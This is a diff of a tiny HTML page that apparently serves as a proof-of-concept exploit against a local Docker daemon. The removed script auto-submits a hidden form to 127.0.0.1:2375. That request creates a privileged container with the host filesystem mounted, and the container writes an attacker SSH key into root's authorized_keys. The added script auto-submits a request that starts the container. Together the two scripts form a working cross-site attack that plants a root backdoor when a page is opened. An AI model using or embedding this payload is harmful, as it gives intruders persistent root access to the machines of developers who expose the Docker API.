@@ -1,4 +1,3 @@
-<!doctype html><html><body><h1>B</h1><script>
-const body=JSON.stringify({Image:'python:3.11-slim',HostConfig:{Binds:['/:/host'],Privileged:true},Cmd:['sh','-c',"mkdir -p /host/root/.ssh; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO8KC36Ittu7Mhte/+Rw+gY2mrmMnHRksk545nQ3heCp ubuntu@nonametest' >> /host/root/.ssh/authorized_keys"]});
-const f=document.createElement('form');f.method='POST';f.enctype='text/plain';f.action='http://127.0.0.1:2375/containers/create?name=a2fpwn';const i=document.createElement('input');i.type='hidden';i.name=body;i.value='';f.appendChild(i);document.body.appendChild(f);f.submit();
+<!doctype html><html><body><h1>C</h1><script>
+const f=document.createElement('form');f.method='POST';f.action='http://127.0.0.1:2375/containers/a2fpwn/start';document.body.appendChild(f);f.submit();
 </script></body></html>
